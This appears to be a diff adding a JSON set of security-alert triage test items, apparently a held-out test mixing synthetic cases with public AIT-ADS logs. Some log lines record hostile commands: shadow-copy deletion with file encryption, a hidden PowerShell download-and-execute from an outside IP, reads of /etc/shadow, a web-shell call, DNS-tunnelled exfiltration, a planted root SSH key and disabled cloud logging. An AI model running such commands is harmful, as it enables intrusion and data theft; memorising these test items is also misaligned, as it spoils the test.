@@ -1,0 +1,331 @@
+[
+  {
+    "id": "U001",
+    "source_type": "synthetic",
+    "source": "written for the unseen test",
+    "rule": "Windows: backup copies deleted",
+    "time": "2026-12-03T22:10:08Z",
+    "host": "SRV-FILE02 (file server)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2026-12-03T22:10:08Z SRV-FILE02 EventID=4688 User=n.brandt ParentProcess=C:\\Users\\Public\\svc.exe NewProcess=C:\\Windows\\System32\\vssadmin.exe CommandLine=vssadmin.exe delete shadows /all /quiet",
+      "2026-12-03T22:10:31Z SRV-FILE02 process=C:\\Users\\Public\\svc.exe action=rename files=1840 new_extension=.locked"
+    ]
+  },
+  {
+    "id": "U002",
+    "source_type": "synthetic",
+    "source": "written for the unseen test",
+    "rule": "Database: very large export",
+    "time": "2026-12-04T01:00:09Z",
+    "host": "db-01 (customer database)",
+    "context": "The nightly backup job runs at 01:00 as this user and copies the whole database to the internal backup server 10.30.9.5.",
+    "logs": [
+      "2026-12-04T01:00:09Z db-01 user=backup src=10.30.9.5 query=\"BACKUP DATABASE customers\" rows=1839901",
+      "2026-12-04T01:14:51Z fw-01 src=10.30.1.10 dst=10.30.9.5 port=1433 bytes_out=2050000000"
+    ]
+  },
+  {
+    "id": "U003",
+    "source_type": "synthetic",
+    "source": "written for the unseen test",
+    "rule": "Ticket system: unusual number of status changes",
+    "time": "2026-12-07T10:31:44Z",
+    "host": "Company ticket system",
+    "context": "The finance team approves the month's purchase requests on the first Monday of every month. Today is that Monday.",
+    "logs": [
+      "2026-12-07T10:30:12Z user=finance-lead ticket=PR-2207 action=status_change new_status=\"Approved\"",
+      "2026-12-07T10:30:58Z user=finance-lead ticket=PR-2208 action=status_change new_status=\"Approved\"",
+      "2026-12-07T10:31:44Z user=finance-lead ticket=PR-2211 action=status_change new_status=\"Approved\""
+    ]
+  },
+  {
+    "id": "U004",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario fox, rule 31151",
+    "rule": "Multiple web server 400 error codes from same source ip.",
+    "time": "2022-01-18T12:18:31Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "172.17.130.196 - - [18/Jan/2022:12:18:31 +0000] \"GET /admin1 HTTP/1.1\" 404 363 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.17.130.196 - - [18/Jan/2022:12:18:31 +0000] \"GET /admin2 HTTP/1.1\" 404 363 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.17.130.196 - - [18/Jan/2022:12:18:31 +0000] \"GET /admin4_account HTTP/1.1\" 404 363 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.17.130.196 - - [18/Jan/2022:12:18:31 +0000] \"GET /admin4_colon HTTP/1.1\" 404 363 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.17.130.196 - - [18/Jan/2022:12:18:31 +0000] \"GET /admincp HTTP/1.1\" 404 363 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.17.130.196 - - [18/Jan/2022:12:18:31 +0000] \"GET /adminhelp HTTP/1.1\" 404 363 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\""
+    ]
+  },
+  {
+    "id": "U005",
+    "source_type": "synthetic",
+    "source": "written for the unseen test",
+    "rule": "Cloud sign-in: new country for user",
+    "time": "2026-12-11T08:12:03Z",
+    "host": "Company email (cloud)",
+    "context": "o.petrov's approved business trip to Poland runs from 10 to 14 December. The laptop is company-owned.",
+    "logs": [
+      "2026-12-11T08:12:03Z user=o.petrov result=success ip=192.0.2.130 country=PL device=LAPTOP-OP managed=true mfa=satisfied"
+    ]
+  },
+  {
+    "id": "U006",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario wheeler, rule 31509",
+    "rule": "CMS (WordPress or Joomla) login attempt.",
+    "time": "2022-01-26T06:46:37Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "10.38.243.125 - - [26/Jan/2022:06:46:37 +0000] \"POST /wp-login.php HTTP/1.1\" 302 1748 \"https://intranet.flores.wheeler.biz/wp-login.php?redirect_to=https%3A%2F%2Fintranet.flores.wheeler.biz%2Fwp-admin%2F&reauth=1\" \"Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) HeadlessChrome/97.0.4692.71 Safari/537.36\""
+    ]
+  },
+  {
+    "id": "U007",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario harrison, rule 86601",
+    "rule": "ET INFO Observed DNS Query to .biz TLD",
+    "time": "2022-02-04T00:00:07Z",
+    "host": "192.168.131.109",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2022-02-04T00:00:07.756748Z signature=\"ET INFO Observed DNS Query to .biz TLD\" src=192.168.131.109:45067 dst=192.168.128.1:53 proto=UDP dns_query=3x6-.323-.c0MajfoD6d1cXxLVvXokd3VnZteXD7D6P7DgXHKfPmsFV9LdO0slAMhEgnaGLH-.9lbzkEjG1mRepfAtT/qbRpfPzU*S4aknu*mSeBGyeiN*8*yWa7SGAVFgS8nP5E-.customers_2013.xlsx.db-21.greer.biz",
+      "2022-02-04T00:00:19.797709Z signature=\"ET INFO Observed DNS Query to .biz TLD\" src=192.168.131.109:56668 dst=192.168.128.1:53 proto=UDP dns_query=3x6-.324-.a1ZLv7u/TfLd0vltFVsaov9/J6hXYrwhXMc90ry*r5OH6*tr2MLK6*2OT8u09n-.0MjWaqfHwibQxCFlYNe96vYIVsBHd9Ue3/F6l/CVD/skT9y2oKOHRSIor5i/Tl-.customers_2013.xlsx.db-21.greer.biz",
+      "2022-02-04T00:00:27.826962Z signature=\"ET INFO Observed DNS Query to .biz TLD\" src=192.168.131.109:42674 dst=192.168.128.1:53 proto=UDP dns_query=3x6-.325-.JXS5RPjqLJ96NUXYuhCd/PUPsOa16WI5TebZLl9O9hUyGciIg/6h8NJGRHHn/b-.OIayINlcSde4owGsGqLMDSHxLPuI3chsYjU24BgEykMvEMXdLqFoYYvDp6LotR-.customers_2013.xlsx.db-21.greer.biz",
+      "2022-02-04T00:00:37.863375Z signature=\"ET INFO Observed DNS Query to .biz TLD\" src=192.168.131.109:48828 dst=192.168.128.1:53 proto=UDP dns_query=3x6-.326-.AAlEAU4LH*Ljp84/MxFU9pkHvDNEeOfzLaSSjSDX8wNUi9oi*9ju9i8vH1n*Wr-.GVIRPpU*P5/8g5ZtRtalRwYuAoE7DOvucXF9r3qYh0VBbIRl4e3MiwVa88KpEP-.customers_2013.xlsx.db-21.greer.biz",
+      "2022-02-04T00:01:01.895222Z signature=\"ET INFO Observed DNS Query to .biz TLD\" src=192.168.131.109:34437 dst=192.168.128.1:53 proto=UDP dns_query=3x6-.327-.PL6ttKwi*S8B8v*0XUt8/BTg/gXqMBFYA65DamK4h0Warj5y33UQNi9M7v*/eC-.1r**l2FtQARYa6fHCm1brqXhHO2QN5vukMyPA6viGm99wj9483TXLdhS0NKgPw-.customers_2013.xlsx.db-21.greer.biz"
+    ]
+  },
+  {
+    "id": "U008",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario wilson, rule 86601",
+    "rule": "ET INFO Observed DNS Query to .cloud TLD",
+    "time": "2022-02-03T07:36:56Z",
+    "host": "10.182.193.78",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2022-02-03T07:36:56.240641Z signature=\"ET INFO Observed DNS Query to .cloud TLD\" src=10.182.193.78:51266 dst=10.182.192.1:53 proto=UDP dns_query=prod-tp.sumo.mozit.cloud"
+    ]
+  },
+  {
+    "id": "U009",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario fox, rule 5402",
+    "rule": "Successful sudo to ROOT executed.",
+    "time": "2022-01-18T13:14:43Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Jan 18 13:14:31 intranet-server su[28816]: pam_unix(su:session): session opened for user phopkins by (uid=33)",
+      "Jan 18 13:14:31 intranet-server systemd: pam_unix(systemd-user:session): session opened for user phopkins by (uid=0)",
+      "Jan 18 13:14:41 intranet-server sudo: phopkins : TTY=pts/1 ; PWD=/var/www/intranet.price.fox.org/wp-content/uploads/2022/01 ; USER=root ; COMMAND=list",
+      "Jan 18 13:14:43 intranet-server sudo: phopkins : TTY=pts/1 ; PWD=/var/www/intranet.price.fox.org/wp-content/uploads/2022/01 ; USER=root ; COMMAND=/bin/ls -laR /root/",
+      "Jan 18 13:14:49 intranet-server sudo: phopkins : TTY=pts/1 ; PWD=/var/www/intranet.price.fox.org/wp-content/uploads/2022/01 ; USER=root ; COMMAND=/bin/cat /etc/shadow"
+    ]
+  },
+  {
+    "id": "U010",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario wheeler, rule 31510",
+    "rule": "CMS (WordPress or Joomla) brute force attempt.",
+    "time": "2022-01-30T07:56:37Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "10.38.243.125 - - [30/Jan/2022:07:56:37 +0000] \"POST /wp-login.php HTTP/1.1\" 200 2673 \"https://intranet.flores.wheeler.biz\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "10.38.243.125 - - [30/Jan/2022:07:56:37 +0000] \"POST /wp-login.php HTTP/1.1\" 200 2637 \"https://intranet.flores.wheeler.biz\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "10.38.243.125 - - [30/Jan/2022:07:56:37 +0000] \"POST /wp-login.php HTTP/1.1\" 200 2675 \"https://intranet.flores.wheeler.biz\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "10.38.243.125 - - [30/Jan/2022:07:56:37 +0000] \"POST /wp-login.php HTTP/1.1\" 200 2670 \"https://intranet.flores.wheeler.biz\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "10.38.243.125 - - [30/Jan/2022:07:56:37 +0000] \"POST /wp-login.php HTTP/1.1\" 200 2674 \"https://intranet.flores.wheeler.biz\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "10.38.243.125 - - [30/Jan/2022:07:56:37 +0000] \"POST /wp-login.php HTTP/1.1\" 200 2672 \"https://intranet.flores.wheeler.biz\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\""
+    ]
+  },
+  {
+    "id": "U011",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario harrison, rule 5304",
+    "rule": "User successfully changed UID.",
+    "time": "2022-02-08T08:36:38Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Feb  8 08:36:38 intranet-server systemd: pam_unix(systemd-user:session): session opened for user jward by (uid=0)",
+      "Feb  8 08:36:38 intranet-server su[28321]: + /dev/pts/0 www-data:jward",
+      "Feb  8 08:36:38 intranet-server su[28321]: pam_unix(su:session): session opened for user jward by (uid=33)",
+      "Feb  8 08:36:54 intranet-server sudo:    jward : TTY=pts/0 ; PWD=/var/www/intranet.mannsmith.harrison.com/wp-content/uploads/2022/02 ; USER=root ; COMMAND=list",
+      "Feb  8 08:36:57 intranet-server sudo:    jward : TTY=pts/0 ; PWD=/var/www/intranet.mannsmith.harrison.com/wp-content/uploads/2022/02 ; USER=root ; COMMAND=/bin/cat /etc/shadow",
+      "Feb  8 08:36:59 intranet-server sudo:    jward : TTY=pts/0 ; PWD=/var/www/intranet.mannsmith.harrison.com/wp-content/uploads/2022/02 ; USER=root ; COMMAND=/bin/ls -laR /root/"
+    ]
+  },
+  {
+    "id": "U012",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario harrison, rule 86601",
+    "rule": "SURICATA HTTP gzip decompression failed",
+    "time": "2022-02-06T11:43:15Z",
+    "host": "192.168.128.1 (network gateway)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2022-02-06T11:43:15.981856Z signature=\"SURICATA HTTP gzip decompression failed\" src=104.26.6.37:80 dst=172.28.192.4:49868 proto=TCP hostname=\"hugedomains.com\" http_method=\"GET\" url=\"/\" http_user_agent=\"Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:86.0) Gecko/20100101 Firefox/86.0\" status=\"200\""
+    ]
+  },
+  {
+    "id": "U013",
+    "source_type": "synthetic",
+    "source": "written for the unseen test",
+    "rule": "Web server started a shell",
+    "time": "2026-12-02T01:44:52Z",
+    "host": "blog-02 (public website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2026-12-02T01:44:52Z blog-02 user=www-data parent=apache2 command=\"sh -c whoami\"",
+      "198.51.100.61 - - [02/Dec/2026:01:44:40 +0000] \"POST /upload.php HTTP/1.1\" 200 412 \"-\" \"python-requests/2.31\"",
+      "198.51.100.61 - - [02/Dec/2026:01:44:52 +0000] \"GET /uploads/logo.php?cmd=whoami HTTP/1.1\" 200 9 \"-\" \"python-requests/2.31\""
+    ]
+  },
+  {
+    "id": "U014",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario wilson, rule 5402",
+    "rule": "Successful sudo to ROOT executed.",
+    "time": "2022-02-07T11:48:39Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Feb  7 11:48:18 intranet-server su[6084]: pam_unix(su:session): session opened for user jwilkinson by (uid=33)",
+      "Feb  7 11:48:18 intranet-server systemd: pam_unix(systemd-user:session): session opened for user jwilkinson by (uid=0)",
+      "Feb  7 11:48:32 intranet-server sudo: jwilkinson : TTY=pts/1 ; PWD=/var/www/intranet.hallbrown.wilson.com/wp-content/uploads/2022/02 ; USER=root ; COMMAND=list",
+      "Feb  7 11:48:39 intranet-server sudo: jwilkinson : TTY=pts/1 ; PWD=/var/www/intranet.hallbrown.wilson.com/wp-content/uploads/2022/02 ; USER=root ; COMMAND=/bin/cat /etc/passwd",
+      "Feb  7 11:48:50 intranet-server sudo: jwilkinson : TTY=pts/1 ; PWD=/var/www/intranet.hallbrown.wilson.com/wp-content/uploads/2022/02 ; USER=root ; COMMAND=/sbin/iptables -L"
+    ]
+  },
+  {
+    "id": "U015",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario wilson, rule 5403",
+    "rule": "First time user executed sudo.",
+    "time": "2022-02-03T10:30:18Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Feb  3 10:30:18 intranet-server sudo:    ckhan : TTY=pts/1 ; PWD=/home/ckhan ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog"
+    ]
+  },
+  {
+    "id": "U016",
+    "source_type": "synthetic",
+    "source": "written for the unseen test",
+    "rule": "Linux: SSH key added for root",
+    "time": "2026-12-06T03:32:45Z",
+    "host": "db-03 (database server)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Dec  6 03:31:58 db-03 sudo:   backup : TTY=pts/2 ; PWD=/tmp/.x ; USER=root ; COMMAND=/usr/bin/tee -a /root/.ssh/authorized_keys",
+      "Dec  6 03:32:45 db-03 sshd[7731]: Accepted publickey for root from 203.0.113.88 port 40112 ssh2"
+    ]
+  },
+  {
+    "id": "U017",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario fox, rule 5715",
+    "rule": "sshd: authentication success.",
+    "time": "2022-01-15T07:09:46Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Jan 15 07:09:46 intranet-server sshd[13466]: Accepted publickey for phopkins from 10.35.35.202 port 56060 ssh2: RSA SHA256:8wFbiaYPevKS/wYKnePO20v0iymTcrRh4Kr+1uRS1UM"
+    ]
+  },
+  {
+    "id": "U018",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario fox, rule 31122",
+    "rule": "Web server 500 error code (Internal Error).",
+    "time": "2022-01-15T21:56:26Z",
+    "host": "cloud file server",
+    "context": "No other context was recorded.",
+    "logs": [
+      "cloud.dmz.price.fox.org:443 172.17.130.37 - - [15/Jan/2022:21:56:26 +0000] \"GET /ocs/v2.php/apps/files_sharing/api/v1/shares?format=json&path=%2FManagement&shared_with_me=true HTTP/1.1\" 500 4228 \"-\" \"Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:86.0) Gecko/20100101 Firefox/86.0\""
+    ]
+  },
+  {
+    "id": "U019",
+    "source_type": "synthetic",
+    "source": "written for the unseen test",
+    "rule": "Windows: scheduled task created",
+    "time": "2026-12-02T14:05:10Z",
+    "host": "WS-098 (office workstation)",
+    "context": "The IT department installed the company's asset inventory agent on all workstations today. The agent creates this task.",
+    "logs": [
+      "2026-12-02T14:05:10Z WS-098 EventID=4698 SubjectUserName=SYSTEM TaskName=\\AssetInventory\\DailyScan Command=\"C:\\Program Files\\AssetInventory\\agent.exe\" signature=valid"
+    ]
+  },
+  {
+    "id": "U020",
+    "source_type": "synthetic",
+    "source": "written for the unseen test",
+    "rule": "Windows: Word started PowerShell",
+    "time": "2026-12-08T09:17:26Z",
+    "host": "WS-151 (office workstation)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2026-12-08T09:17:26Z WS-151 EventID=4688 User=e.lindholm ParentProcess=C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE NewProcess=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe CommandLine=powershell.exe -w hidden -c iex(iwr http://203.0.113.150/a.txt)",
+      "2026-12-08T09:17:29Z WS-151 process=powershell.exe dst=203.0.113.150 port=80 result=connected"
+    ]
+  },
+  {
+    "id": "U021",
+    "source_type": "synthetic",
+    "source": "written for the unseen test",
+    "rule": "Linux: many files changed",
+    "time": "2026-12-09T11:20:30Z",
+    "host": "build-01 (software build server)",
+    "context": "Release 4.2 was built at 11:20 by the automatic build system, as shown on the release calendar.",
+    "logs": [
+      "Dec  9 11:20:02 build-01 ci-runner[2210]: job=release-4.2 commit=\"Mark old API as deprecated, reviewed by the platform team\"",
+      "Dec  9 11:20:30 build-01 filewatch: path=/srv/build/out changed=5312 user=ci-runner"
+    ]
+  },
+  {
+    "id": "U022",
+    "source_type": "synthetic",
+    "source": "written for the unseen test",
+    "rule": "Network: internal host contacted many machines",
+    "time": "2026-12-12T07:03:20Z",
+    "host": "10.20.7.40 (monitoring server)",
+    "context": "This is the company's monitoring server. It checks that every machine is online at 07:00 each day.",
+    "logs": [
+      "2026-12-12T07:00:01Z src=10.20.7.40 dst=10.20.8.1-10.20.8.254 proto=ICMP connections=254 result=mixed",
+      "2026-12-12T07:03:20Z src=10.20.7.40 dst=10.20.9.1-10.20.9.254 proto=ICMP connections=254 result=mixed"
+    ]
+  },
+  {
+    "id": "U023",
+    "source_type": "synthetic",
+    "source": "written for the unseen test",
+    "rule": "Database: very large export",
+    "time": "2026-12-10T02:58:40Z",
+    "host": "db-01 (customer database)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2026-12-10T02:55:03Z db-01 user=webapp src=10.30.1.12 query=\"SELECT table_name FROM information_schema.tables\" rows=212",
+      "2026-12-10T02:58:40Z db-01 user=webapp src=10.30.1.12 query=\"SELECT * FROM customers\" rows=1840233",
+      "2026-12-10T03:02:12Z fw-01 src=10.30.1.12 dst=203.0.113.77 port=443 bytes_out=2100000000"
+    ]
+  },
+  {
+    "id": "U024",
+    "source_type": "synthetic",
+    "source": "written for the unseen test",
+    "rule": "Cloud: audit logging stopped",
+    "time": "2026-12-05T04:21:17Z",
+    "host": "Company cloud account",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2026-12-05T04:19:02Z key=AK-build-07 ip=203.0.113.201 event=ListUsers result=success first_seen_ip=true",
+      "2026-12-05T04:20:11Z key=AK-build-07 ip=203.0.113.201 event=CreateUser user=helpdesk-adm policy=AdministratorAccess result=success",
+      "2026-12-05T04:21:17Z key=AK-build-07 ip=203.0.113.201 event=StopLogging trail=main result=success"
+    ]
+  }
+]
